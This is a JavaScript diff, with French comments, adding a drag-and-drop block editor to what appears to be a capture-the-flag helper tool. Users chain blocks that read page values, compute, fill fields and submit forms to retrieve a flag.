+    ${def.ins ? `<span class="wp-port in" title="entrée : lâche une flèche ici"></span>` : ""}
+    ${def.noOut ? "" : `<span class="wp-port out" title="tire une flèche depuis ici"></span>`}
+  </div>`;
+}
+
+// ── tableau : rendu, flèches, glisser ──
+function wpRender() {
+  if (!wp.graph) return;
+  wpRenderBoard();
+  wpRenderEditor();
+  wpMarks();
+}
+function wpRenderBoard() {
+  const b = $("#wp-board");
+  if (!b || !wp.graph) return;
+  const g = wp.graph;
+  b.innerHTML = `<svg class="wp-links" aria-hidden="true"><defs><marker id="wp-arrow" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse"><path d="M0,0 L10,5 L0,10 z"></path></marker></defs></svg>` +
+    g.nodes.map(wpNodeHTML).join("") +
+    (g.nodes.length ? "" : `<div class="wp-board-empty muted">Pas encore d'étape. Clique sur un QR ou un texte dans l'aperçu au-dessus, ou ajoute un bloc avec les boutons « ajouter ».</div>`);
+  b.querySelectorAll(".wp-node").forEach(el => wpWireNode(el, wpNode(el.dataset.id)));
+  wpUnoverlap();
+  wpSizeBoard();
+  wpDrawLinks();
+}
+// Un bloc qui grandit (réponse longue...) ne doit pas recouvrir celui du
+// dessous : on pousse vers le bas les blocs qui se chevauchent.
+function wpUnoverlap() {
+  const els = [...document.querySelectorAll("#wp-board .wp-node")].map(el => ({ el, n: wpNode(el.dataset.id) })).filter(o => o.n);
+  els.sort((p, q) => p.n.y - q.n.y);
+  for (let i = 0; i < els.length; i++) {
+    for (let j = 0; j < i; j++) {
+      const A = els[j], B = els[i];
+      const overlapX = A.n.x < B.n.x + B.el.offsetWidth && B.n.x < A.n.x + A.el.offsetWidth;
+      const bottom = A.n.y + A.el.offsetHeight + 12;
+      if (overlapX && B.n.y < bottom && B.n.y >= A.n.y) { B.n.y = bottom; B.el.style.top = B.n.y + "px"; }
+    }
+  }
+}
+function wpSizeBoard() {
+  const b = $("#wp-board");
+  let h = 260, w = 0;
+  b.querySelectorAll(".wp-node").forEach(el => { h = Math.max(h, el.offsetTop + el.offsetHeight + 40); w = Math.max(w, el.offsetLeft + el.offsetWidth + 24); });
+  b.style.height = h + "px";
+  b.style.minWidth = Math.max(1030, w) + "px";
+}
+function wpPortXY(id, side) {
+  const el = document.querySelector(`.wp-node[data-id="${id}"]`);
+  if (!el) return null;
+  return { x: el.offsetLeft + (side === "out" ? el.offsetWidth : 0), y: el.offsetTop + 19 };
+}
+function wpCurve(a, c) {
+  const dx = Math.max(40, Math.abs(c.x - a.x) / 2);
+  return `M${a.x},${a.y} C${a.x + dx},${a.y} ${c.x - dx},${c.y} ${c.x},${c.y}`;
+}
+function wpDrawLinks() {
+  const b = $("#wp-board"), svg = b.querySelector(".wp-links");
+  svg.querySelectorAll("path.wp-link, path.wp-link-tmp").forEach(p => p.remove());
+  b.querySelectorAll(".wp-link-del").forEach(x => x.remove());
+  wp.graph.links.forEach((l, i) => {
+    const a = wpPortXY(l.from, "out"), c = wpPortXY(l.to, "in");
+    if (!a || !c) return;
+    const p = document.createElementNS("http://www.w3.org/2000/svg", "path");
+    p.setAttribute("d", wpCurve(a, c)); p.setAttribute("class", "wp-link"); p.setAttribute("marker-end", "url(#wp-arrow)");
+    p.style.stroke = WP_TYPES[wpNode(l.from)?.type]?.color || "#888";
+    svg.appendChild(p);
+    const del = document.createElement("button");
+    del.type = "button"; del.className = "wp-link-del"; del.textContent = "×"; del.title = "supprimer cette flèche";
+    del.setAttribute("aria-label", "supprimer cette flèche");
+    del.style.left = ((a.x + c.x) / 2 - 9) + "px"; del.style.top = ((a.y + c.y) / 2 - 9) + "px";
+    del.addEventListener("click", () => { wp.graph.links.splice(i, 1); wpSave(); wpRender(); });
+    b.appendChild(del);
+  });
+}
+function wpReaches(from, to) {   // existe-t-il un chemin from -> to ?
+  const seen = new Set([from]), todo = [from];
+  while (todo.length) {
+    const k = todo.pop();
+    if (k === to) return true;
+    wp.graph.links.filter(l => l.from === k).forEach(l => { if (!seen.has(l.to)) { seen.add(l.to); todo.push(l.to); } });
+  }
+  return false;
+}
+function wpLink(from, to) {
+  const g = wp.graph, src = wpNode(from), dst = wpNode(to);
+  if (!src || !dst || from === to) return;
+  const def = WP_TYPES[dst.type];
+  if (!def.ins) { wpNotice(`« ${def.label} » ne reçoit pas de donnée.`); return; }
+  if (wpReaches(to, from)) { wpNotice("Cette flèche ferait une boucle."); return; }
+  if (g.links.some(l => l.from === from && l.to === to)) return;
+  if (def.ins === 1) g.links = g.links.filter(l => l.to !== to);
+  g.links.push({ from, to });
+  // calcul encore vide : il commence par la donnée reçue
+  if (dst.type === "calc" && !dst.rule.blockTree && src.name) {
+    dst.rule.blockTree = { t: "var", name: src.name };
+    dst.formula = src.name;
+  }
+  if (dst.type === "calc") wp.sel = dst.id;
+  wpSave(); wpRender();
+}
+function wpRenameRefs(old, nu) {
+  const ren = (t) => { if (!t) return; if (t.t === "var" && t.name === old) t.name = nu; if (t.t === "op") { ren(t.a); ren(t.b); } if (t.t === "fn") (t.args || []).forEach(ren); };
+  wp.graph.nodes.filter(n => n.type === "calc").forEach(n => {
+    ren(n.rule.blockTree); (n.rule.blockLoose || []).forEach(x => ren(x.n));
+    const c = compileBlock(n.rule.blockTree); n.formula = c.ok ? c.s : n.formula;
+  });
+}
+function wpWireNode(el, n) {
+  if (!n) return;
+  const q = (s) => el.querySelector(s);
+  el.addEventListener("pointerdown", (e) => {
+    if (wp.sel !== n.id && !e.target.closest(".wp-port")) {
+      wp.sel = n.id;
+      $$(".wp-node").forEach(x => x.classList.toggle("sel", x.dataset.id === n.id));
+      wpRenderEditor();
+    }
+  });
+  q(".wp-node-del").addEventListener("click", () => {
+    wp.graph.nodes = wp.graph.nodes.filter(x => x !== n);
+    wp.graph.links = wp.graph.links.filter(l => l.from !== n.id && l.to !== n.id);
+    delete wp.runs[n.id]; if (wp.sel === n.id) wp.sel = null;
+    wpSave(); wpRender();
+  });
+  // déplacer par le titre
+  q(".wp-node-h").addEventListener("pointerdown", (e) => {
+    if (e.target.closest("button")) return;
+    e.preventDefault();
+    const sx = e.clientX, sy = e.clientY, ox = n.x, oy = n.y;
+    el.setPointerCapture(e.pointerId);
+    el.classList.add("dragging");
+    const move = (ev) => {
+      n.x = Math.max(0, ox + ev.clientX - sx); n.y = Math.max(0, oy + ev.clientY - sy);
+      el.style.left = n.x + "px"; el.style.top = n.y + "px";
+      wpDrawLinks();
+    };
+    const up = () => { el.removeEventListener("pointermove", move); el.classList.remove("dragging"); wpSizeBoard(); wpDrawLinks(); wpSave(); };
+    el.addEventListener("pointermove", move);
+    el.addEventListener("pointerup", up, { once: true });
+    el.addEventListener("pointercancel", up, { once: true });
+  });
+  // tirer une flèche depuis la sortie
+  q(".wp-port.out")?.addEventListener("pointerdown", (e) => {
+    e.preventDefault(); e.stopPropagation();
+    const b = $("#wp-board"), svg = b.querySelector(".wp-links");
+    const a = wpPortXY(n.id, "out");
+    const tmp = document.createElementNS("http://www.w3.org/2000/svg", "path");
+    tmp.setAttribute("class", "wp-link-tmp"); tmp.setAttribute("marker-end", "url(#wp-arrow)");
+    svg.appendChild(tmp);
+    const port = e.currentTarget;
+    port.setPointerCapture(e.pointerId);
+    const at = (ev) => { const rc = b.getBoundingClientRect(); return { x: ev.clientX - rc.left, y: ev.clientY - rc.top }; };
+    const move = (ev) => {
+      tmp.setAttribute("d", wpCurve(a, at(ev)));
+      $$(".wp-node.drop-ok").forEach(x => x.classList.remove("drop-ok"));
+      document.elementFromPoint(ev.clientX, ev.clientY)?.closest(".wp-node")?.classList.add("drop-ok");
+    };
+    const up = (ev) => {
+      port.removeEventListener("pointermove", move);
+      tmp.remove();
+      $$(".wp-node.drop-ok").forEach(x => x.classList.remove("drop-ok"));
+      const hit = document.elementFromPoint(ev.clientX, ev.clientY)?.closest(".wp-node");
+      if (hit && hit.dataset.id !== n.id) wpLink(n.id, hit.dataset.id);
+    };
+    port.addEventListener("pointermove", move);
+    port.addEventListener("pointerup", up, { once: true });
+  });
+  // paramètres
+  q(".wn-name")?.addEventListener("change", (e) => {
+    const old = n.name, nu = wpUniq(e.target.value.trim().replace(/[^\w]/g, "_") || old || "x", n);
+    if (nu === old) { e.target.value = old; return; }
+    n.name = nu; wpRenameRefs(old, nu); wpSave(); wpRender();
+  });
+  q(".wn-kind")?.addEventListener("change", (e) => { n.kind = e.target.value; wpSave(); wpRenderBoard(); });
+  q(".wn-regex")?.addEventListener("input", (e) => { n.regex = e.target.value; wpSave(); });
+  q(".wn-attr")?.addEventListener("input", (e) => { n.attr = e.target.value; wpSave(); });
+  q(".wn-filter")?.addEventListener("input", (e) => { n.filter = e.target.value; wpSave(); });
+  q(".wn-filter")?.addEventListener("change", () => { const v = el.querySelector(".wp-node-v"); if (v) v.innerHTML = wpValueHTML(n); wpDrawLinks(); });
+  q(".wn-format")?.addEventListener("change", (e) => { n.format = e.target.value; wpSave(); });
+  q(".wn-value")?.addEventListener("input", (e) => { n.value = e.target.value; wpSave(); });
+  q(".wn-pick")?.addEventListener("click", () => {
+    const m = n.type === "read" ? (n.kind === "qr" ? "qr" : "text") : n.type === "write" ? "field" : "submit";
+    wpSetMode(m, n.id);
+    wpNotice("Clique maintenant dans l'aperçu de la page.", false);
+    $("#wp-frame-wrap, .wp-frame-wrap")?.scrollIntoView({ block: "center", behavior: "smooth" });
+  });
+  q(".wn-unsel")?.addEventListener("click", () => { n.sel = null; n.desc = ""; wpSave(); wpRender(); });
+  q(".wn-edit")?.addEventListener("click", () => { wp.sel = n.id; wpRender(); $("#wp-node-edit").scrollIntoView({ block: "nearest", behavior: "smooth" }); });
+}
+// Éditeur de blocs du calcul sélectionné (même éditeur que l'onglet Socket).
+function wpRenderEditor() {
+  const host = $("#wp-node-edit");
+  const n = wp.sel ? wpNode(wp.sel) : null;
+  if (!n || n.type !== "calc") {
+    host.innerHTML = wp.graph.nodes.some(x => x.type === "calc") ? `<p class="muted wp-edit-hint">Clique sur un bloc « Calcul » pour composer son opération ici.</p>` : "";
+    return;
+  }
+  host.innerHTML = `<h3 class="pr-sec-t">Calcul « ${escapeHtml(n.name)} » : compose l'opération avec les entrées reçues</h3><div class="pwn-rule wp-rule"><div class="pr-blocks-editor"></div></div>`;
+  renderBlockEditor(host.querySelector(".wp-rule"), wpCalcRule(n));
+}
+$$(".wp-addnode").forEach(b => b.addEventListener("click", () => {
+  if (!wp.loaded) wpLoad();
+  const n = wpAddNode(b.dataset.type);
+  wp.sel = n.id;
+  wpSave(); wpRender();
+  if (n.type === "read") wpNotice("Bloc « Lire » ajouté : clique « désigner » dedans, puis sur l'élément dans l'aperçu (ou choisis « regex dans la page »).", false);
+}));
+
+// ── exécuter ──
+async function wpRun(submit, quiet = false) {
+  if (!wp.loaded) wpLoad();
+  const btn = submit ? $("#btn-wp-solve") : $("#btn-wp-test");
+  const g = wp.graph;
+  if (!g.nodes.length) { if (!quiet) wpNotice("Pas encore d'étape : clique sur un QR ou un texte dans l'aperçu de la page."); return; }
+  if (submit && !g.nodes.some(n => n.type === "submit")) { wpNotice("Ajoute un bloc « Envoyer le formulaire » (ou désigne le champ à remplir dans la page)."); return; }
+  const url = $("#wp-url").value.trim();
+  if (!url && !wp.url) { wpNotice("Charge d'abord la page."); return; }
+  g.nodes.filter(n => n.type === "calc").forEach(n => { const c = compileBlock(n.rule.blockTree); if (c.ok) n.formula = c.s; });
+  if (!quiet) setBtnPhase(btn, "busy");
+  try {
+    const d = await API.post("/api/webprog/flow", {
+      sid: wp.sid, url: url || wp.url, reload: !quiet, submit,
+      nodes: g.nodes.map(n => { const { rule, x, y, desc, ...rest } = n; return rest; }),
+      links: g.links, stop: $("#wp-stop").value || undefined,
+      rounds: submit ? Math.max(1, parseInt($("#wp-rounds").value, 10) || 1) : 1,
+    });
+    wp.sid = d.sid;
+    wp.runs = {};
+    for (const [id, r] of Object.entries(d.last.nodes || {})) wp.runs[id] = r;
+    // lecture : la valeur affichée garde le texte brut (le filtre est montré à part)
+    g.nodes.filter(n => n.type === "read").forEach(n => { const r = wp.runs[n.id]; if (r && r.ok && r.raw === undefined) r.raw = r.value; });
+    wpRenderBoard();
+    if (quiet) return;
+    wp.html = d.html; wp.url = d.url; wp.images = d.images || {};
+    wpShowPage();
+    wpShowResult(d, submit);
+    setBtnPhase(btn, d.flag || d.last.ok ? "ok" : "err");
+  } catch (e) {
+    if (!quiet) { wpNotice(wpErr(e)); setBtnPhase(btn, "err"); }
+  }
+}
+function wpShowResult(d, submit) {
+  const last = d.last || {};
+  const parts = [];
+  if (d.flag) parts.push(`<div class="wp-flag">Flag : <code>${escapeHtml(d.flag)}</code> <button type="button" class="btn-link wp-copy">copier</button></div>`);
+  if (last.error) parts.push(`<div class="wp-note bad">${escapeHtml(last.error)}</div>`);
+  const bad = Object.entries(last.nodes || {}).filter(([, r]) => !r.ok);
+  if (bad.length) parts.push(`<div class="wp-note bad">${bad.length} bloc(s) en erreur : voir le message en rouge dans le tableau</div>`);
+  parts.push(`<div class="wp-line muted">${submit ? (last.sent ? `envoyé · ${d.rounds > 1 ? d.rounds + " tours · " : ""}${d.ms} ms au total` : "rien n'a été envoyé") : `test sans envoi · ${d.ms} ms`}</div>`);
+  if (last.sent) parts.push(`<details class="wp-sent"><summary>Requête envoyée (${escapeHtml(last.sent.method)} ${escapeHtml(last.sent.url)} → HTTP ${last.sent.status})</summary><pre class="output">${escapeHtml(last.sent.fields.map(([k, v]) => `${k}=${v}`).join("\n"))}</pre></details>`);
+  $("#wp-result").innerHTML = parts.join("");
+  $("#wp-result .wp-copy")?.addEventListener("click", () => navigator.clipboard?.writeText(d.flag));
+}
+$("#btn-wp-solve").addEventListener("click", () => wpRun(true));
+$("#btn-wp-test").addEventListener("click", () => wpRun(false));
+["wp-rounds", "wp-stop"].forEach(id => $("#" + id).addEventListener("change", () => wpSave()));
+window.addEventListener("resize", () => { if (!$("#prog-web").hidden && wp.graph) wpDrawLinks(); });
